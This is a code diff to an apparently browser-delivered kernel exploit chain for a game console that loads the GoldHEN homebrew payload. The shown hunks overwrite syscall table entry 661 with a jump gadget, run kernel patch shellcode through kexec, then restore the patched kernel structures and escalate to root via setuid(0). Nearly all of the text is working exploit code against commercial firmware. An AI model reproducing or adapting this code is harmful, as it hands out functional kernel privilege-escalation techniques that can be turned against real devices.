@@ -1510,7 +1510,7 @@ function make_kernel_arw(pktopts_sds, dirty_sd, k100_addr, kernel_addr, sds) {
         wcnt = kmem.read32(worker_sock);
         pfcnt = kmem.read32(pipe_file.add(0x28));
         log(`cnts ${mcnt} ${wcnt} ${pfcnt}`);
-
+    
     return [kbase, kmem, p_ucred, [kpipe, pipe_save, pktinfo_p, w_pktinfo]];
 }
 
@@ -1542,9 +1542,9 @@ async function patch_kernel(kbase, kmem, p_ucred, restore_info) {
     for (let off = 0; off < sysent_661_save.size; off += 8) {
         sysent_661_save.write64(off, kmem.read64(sysent_661.add(off)));
     }
-    log(`sysent[611] save addr: ${sysent_661_save.addr}`);
-    log("sysent[611] save data:");
-    hexdump(sysent_661_save);
+    log(`sysent[661] save addr: ${sysent_661_save.addr}`);
+    log("sysent[661] save data:");
+    // hexdump(sysent_661_save);
     // .sy_narg = 6
     kmem.write32(sysent_661, 6);
     // .sy_call = gadgets['jmp qword ptr [rsi]']
@@ -1609,38 +1609,39 @@ async function patch_kernel(kbase, kmem, p_ucred, restore_info) {
         die("test jit exec failed");
     }
 
-    log("mlock saved data for kernel restore");
-    const pipe_save = restore_info[1];
-    restore_info[1] = pipe_save.addr;
-    sysi("mlock", restore_info[1], page_size);
-    restore_info[4] = sysent_661_save.addr;
-    sysi("mlock", restore_info[4], page_size);
-
     log("execute kpatch...");
     mem.cpy(write_addr, patches.addr, patches.size);
-    sys_void("kexec", exec_addr, ...restore_info);
+    // ELF only runs do_patch() — restores are handled by JS below
+    sys_void("kexec", exec_addr);
 
-    // Explicitly close everything, it should happen implicitly already... did
-    // not fix blackscreen issue.
+    // RESTORE sysent[661] first, immediately after kexec returns,
+    // to minimize the window where syscall 661 points to jmp [rsi]
+    log("restore sysent[661]");
+    for (let off = 0; off < sysent_661_save.size; off += 8) {
+        kmem.write64(sysent_661.add(off), sysent_661_save.read64(off));
+    }
+    log("sysent[661] restored");
+	
+    // RESTORE pktinfo fields (cleanup from restricted r/w stage)
+    log("restore pktinfo fields");
+    kmem.write64(restore_info[2], 0); // pktinfo_p  (k100_addr + 0x10)
+    kmem.write64(restore_info[3], 0); // w_pktinfo  (w_pktopts + 0x10)
+    log("pktinfo fields zeroed");
 
-    // log("munlock locked data");
-    // sysi("munlock", restore_info[4], page_size);
-    // sysi("munlock", restore_info[1], page_size);
-    // sysi("munlock", exec_addr, map_size);
+    // RESTORE pipebuf (last kmem operation)
+    log("restore pipebuf");
+    const kpipe = restore_info[0];
+    const pipe_save = restore_info[1]; // Buffer object, not .addr
+    for (let off = 0; off < 0x18; off += 8) {
+        kmem.write64(kpipe.add(off), pipe_save.read64(off));
+    }
+    log("pipebuf restored");
 
-    // log("munmap kpatch shellcode memory");
-    // sysi("munmap", write_addr, map_size);
-    // sysi("munmap", exec_addr, map_size);
-
-    // One works, both cause an OOM error, then works as it reloads because it kpatched properly
-    // log("close JIT fds");
-    // close(write_fd);
-    // close(exec_fd);
-    log('setuid(0)');
+    log("setuid(0)");
     sysi('setuid', 0);
     log('kernel exploit succeeded!');
-    localStorage.ExploitLoaded="yes";
-    sessionStorage.ExploitLoaded="yes";
+    localStorage.ExploitLoaded = "yes";
+    sessionStorage.ExploitLoaded = "yes";
 }
 
 // FUNCTIONS FOR STAGE: SETUP
@@ -1668,7 +1669,7 @@ function setup(block_fd) {
     const greqs = make_reqs1(num_reqs);
     // allocate enough so that we start allocating from a newly created slab
     spray_aio(num_grooms, greqs.addr, num_reqs, groom_ids_p, false);
-    cancel_aios(groom_ids_p, num_grooms);
+    cancel_aios(groom_ids_p, num_grooms);        
     return [block_id, groom_ids];
 }
 
@@ -1693,12 +1694,12 @@ export async function kexploit() {
     } catch (e) {
         localStorage.ExploitLoaded = "no";
     }
-
+    
     if (localStorage.ExploitLoaded === "yes" && sessionStorage.ExploitLoaded != "yes") {
         msgs.innerHTML = "GoldHEN is Already Loaded ...";
         return new Promise(() => {});
     }
-
+ 
     // fun fact:
     // if the first thing you do since boot is run the web browser, WebKit can
     // use all the cores
@@ -1748,7 +1749,7 @@ export async function kexploit() {
 
         log('\nSTAGE: Patch kernel');
         await patch_kernel(kbase, kmem, p_ucred, restore_info);
-
+        
     } finally {
         close(unblock_fd);
 
@@ -1787,7 +1788,7 @@ function malloc32(sz) {
         ptr.backing = new Uint32Array(backing.buffer);
         return ptr;
     }
-
+    
 function array_from_address(addr, size) {
    var og_array = new Uint32Array(0x1000);
     var og_array_i = mem.addrof(og_array).add(0x10);
@@ -1828,12 +1829,20 @@ function runPayload(PLfile) {
   };
 }
 
-kexploit().then(() => {
-	setTimeout(() => {
-		runPayload("./goldhen_2.4b18.10.bin");
-		msgs.innerHTML = "GoldHEN v2.4b18.10 Loaded ...";
-	},500);
-}).catch(() => {
+function hostFail() {
     msgs.innerHTML = "Failed to Load! Restart Your Console ...";
-	msgs.style.color = "yellow";
+    msgs.style.color = "yellow";
+}
+
+kexploit().then(() => {
+    setTimeout(() => {
+        try {
+            runPayload("./goldhen_2.4b18.14.bin");
+            msgs.innerHTML = "GoldHEN v2.4b18.14 Loaded ...";
+        } catch (e) {
+            hostFail();
+        }
+    }, 500);
+}).catch(() => {
+    hostFail();
 });
